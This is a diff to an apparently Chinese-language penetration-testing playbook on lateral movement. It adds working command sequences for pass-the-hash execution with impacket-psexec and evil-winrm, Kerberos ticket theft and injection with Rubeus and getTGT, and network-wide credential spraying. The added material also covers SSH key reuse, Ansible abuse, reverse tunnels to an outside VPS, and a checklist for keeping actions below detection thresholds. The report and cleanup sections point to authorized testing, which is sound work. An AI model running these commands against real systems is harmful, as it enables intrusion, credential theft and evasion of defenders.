@@ -141,6 +141,91 @@ nxc smb <TARGET> --pass-pol -u '<USER>' -p '<PASS>'
 
 判据：②③ 成功时 4624 的 `AuthenticationPackageName` 为 `Kerberos`（NTLM 面消失）；`klist` 能看到 `krbtgt/<DOM>@<DOM>`。
 
+### 补充：1. Windows 远程执行矩阵（挑方式前先看留痕）
+
+| 方式 | 端口 / 通道 | 主要留痕 | 手段 |
+|---|---|---|---|
+| SMB 服务执行 | 445 | 7045 服务创建、`PSEXESVC` | PsExec、`impacket-smbexec`、`sc.exe create` |
+| WMI | 135 / 445 | WMI-Activity 日志、`ADMIN$\__<ts>` | `wmic /node: process call create`、`impacket-wmiexec` |
+| WinRM | 5985 / 5986 | WSMan 日志、4103/4104 脚本块 | `Enter-PSSession`、`evil-winrm`、`nxc winrm` |
+| DCOM | 135 | MMC 进程、DCOM 事件 | `impacket-dcomexec`（`MMC20.Application`） |
+| 计划任务 | 任务服务 | 4698 | `schtasks /create /s <TARGET>`、`impacket-atexec` |
+| RDP | 3389 | 4624 type 10 | `xfreerdp`（Restricted Admin）、会话劫持 `tscon` |
+| 共享落地 | 445 | 文件读写信道（5140/5145） | `\\<TARGET>\C$` + 服务/任务拉起 |
+
+三条先跑（不落任何工具）：
+
+```bash
+# 1) 探活 + 凭据有效性 + 能读哪些共享（一网段一把梭，比逐台试探省噪声）
+nxc smb <CIDR>/24 -u '<USER>' -p '<PASS>' --shares --continue-on-success
+# 2) 只有 hash 没有明文：PtH 远程执行
+impacket-psexec -hashes :<NTHASH> <DOM>/<USER>@<TARGET>
+# 3) 5985 开着就走 WinRM（比 psexec 安静，服务日志少）
+evil-winrm -i <TARGET> -u '<USER>' -H <NTHASH>
+```
+
+命中后按表挑「噪声最低」的那一条执行；能用 WinRM 就不上 PsExec，能 wmiexec 就不 smbexec。
+
+### 补充：2. 凭据复用（PTT / Overpass-the-Hash / pass-the-key）
+
+```bash
+# PTT：导出→注入票据（Rubeus 在 Windows 侧；Linux 侧直接用 ccache）
+Rubeus.exe dump /nowrap            # 导出
+Rubeus.exe ptt /ticket:<BASE64>    # 注入当前会话
+export KRB5CCNAME=/tmp/<USER>.ccache; klist
+
+# Overpass-the-Hash：NTLM hash → TGT（之后全走 Kerberos，NTLM 认证日志消失）
+impacket-getTGT -hashes :<NTHASH> <DOM>/<USER> -dc-ip <DC>
+export KRB5CCNAME=<USER>.ccache
+impacket-psexec -k -no-pass <DOM>/<USER>@<TARGET>.<DOM>
+
+# Pass-the-Key：有 AES256 key（Kerberoast 拿到的服务账号常见）时直接换 TGT
+impacket-getTGT -aesKey <AES256> <DOM>/<USER> -dc-ip <DC>
+
+# 顺序纪律：先 nxc smb 探活与权限，再挑噪声最低的执行方式
+nxc smb <TARGET> -u '<USER>' -p '<PASS>' -d '<DOM>'
+```
+
+判据：`klist` 里有目标域 TGT 且 `-k -no-pass` 能执行命令；只有 `getTGT` 成功而执行失败，是 SPN/时钟问题，不是票据无效。
+
+### 补充：3. Linux 与跳板
+
+```bash
+# SSH 密钥复用（找宿主上的私钥与 agent）
+ls -la ~/.ssh; cat ~/.ssh/known_hosts | cut -d' ' -f1
+ssh-add -l 2>/dev/null                          # 有 agent 直接借身份
+chmod 600 <KEY>; ssh -i <KEY> <USER>@<TARGET> 'id'
+
+# SSH 隧道/代理（打到下一个网段）
+ssh -D 1080 -N -f <USER>@<JUMP>                 # socks5
+ssh -L 8443:<INTERNAL_IP>:443 <USER>@<JUMP>     # 本地端口映射
+ssh -R 9001:<INTERNAL_IP>:22 <USER>@<VPS>       # 反向（目标侧主动连出）
+
+# Ansible / Salt 跳板滥用（控制端常存全量主机凭据）
+cat /etc/ansible/hosts; ls /etc/salt/pki/master/ 2>/dev/null
+ansible all -m shell -a 'id' --private-key=<KEY>
+
+# 隧道选型：socks5 走 chisel/frp/ligolo-ng，多级级联走 Stowaway
+```
+
+判据：隧道要对端能通（`curl --socks5 127.0.0.1:1080 http://<INTERNAL>/`），只有本地端口 listen 成功不算。
+
+### 补充：4. 检测点自检（别被打回）
+
+横向动作会被下面这些日志钉住，执行前先想好怎么解释或怎么降噪：
+
+| 日志 / 事件 | 对应动作 |
+|---|---|
+| 4624 type 3 / type 10 | 网络登录 / RDP 登录 |
+| 4625 集中出现 | 口令喷洒 / 爆破 |
+| 7045 | 服务创建（PsExec、`sc create`） |
+| 4698 | 计划任务创建（`schtasks`、`atexec`） |
+| WMI-Activity（5857/5860/5861） | `wmiexec` / WMI 订阅 |
+| `PSEXESVC` 服务名 + `ADMIN$` 写入 | PsExec |
+| 命令行含 `-enc` / base64 长串 | 编码载荷执行 |
+
+自检三问：这条动作落在哪条日志上？目标有没有 EDR 会拦这个进程树？同一分钟里我打了几个账号（触发锁定/告警的阈值）？低慢小、限速、单发是纪律（细节在 `opsec` 侧）。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
@@ -162,6 +247,10 @@ nxc smb <TARGET> --pass-pol -u '<USER>' -p '<PASS>'
 5. **3389 上 PtH 失败就判 RDP 不可用**：很多环境 `DisableRestrictedAdmin=1`，改走会话劫持或 `tscon`。
 6. **139 上跑 psexec 失败判"没权限"**：139 只跑 SMB1 协商，换 445 或 `rpcclient`。
 7. **3306 用错源 IP 判"拒绝连接"**：MySQL 账号绑定 `user@host`，同一账号从不同源 IP 结果不同。
+8. **`getTGT` 成功就当已经拿下**：TGT 只是票，`-k -no-pass` 执行失败多半是 SPN 写成 IP、或时钟偏差；用 FQDN 并在命令里带 `-dc-ip`。
+9. **SSH 隧道 listen 成功就判"进内网了"**：必须用 `curl --socks5` / `nc` 从隧道真访问一个内网目标才算；本地监听是自证不是突破。
+10. **只打 445 忽略 5985**：很多环境 445 被段间策略封死但 WinRM 放通；445 不通先试 5985/5986 再下结论。
+11. **把 `--continue-on-success` 用在域管账号上**：撞上锁定阈值会一次锁掉一片主机；批量碰撞前先 `--pass-pol` 读锁定策略。
 
 ## 六、清理与留痕
 
@@ -171,6 +260,6 @@ nxc smb <TARGET> --pass-pol -u '<USER>' -p '<PASS>'
 - 每条横向留四列：**源主机 → 目标主机 + 凭据（打码）+ 命令原文 + 回显摘要**；报告靠这四列复现。
 - 时间线对齐：横向动作 UTC 必须能对上目标 4624/4625，否则交付时会被质疑"不是从这台打的"。
 
-## 七、与相邻卡的分工
+## 七、与相邻卡分工
 
 `lateral-movement` 只管"用已有凭据打下一台并留痕"；凭据从哪来归 `host-credential-harvest`，落到域里怎么到域管归 `ad-domain-dominance`。
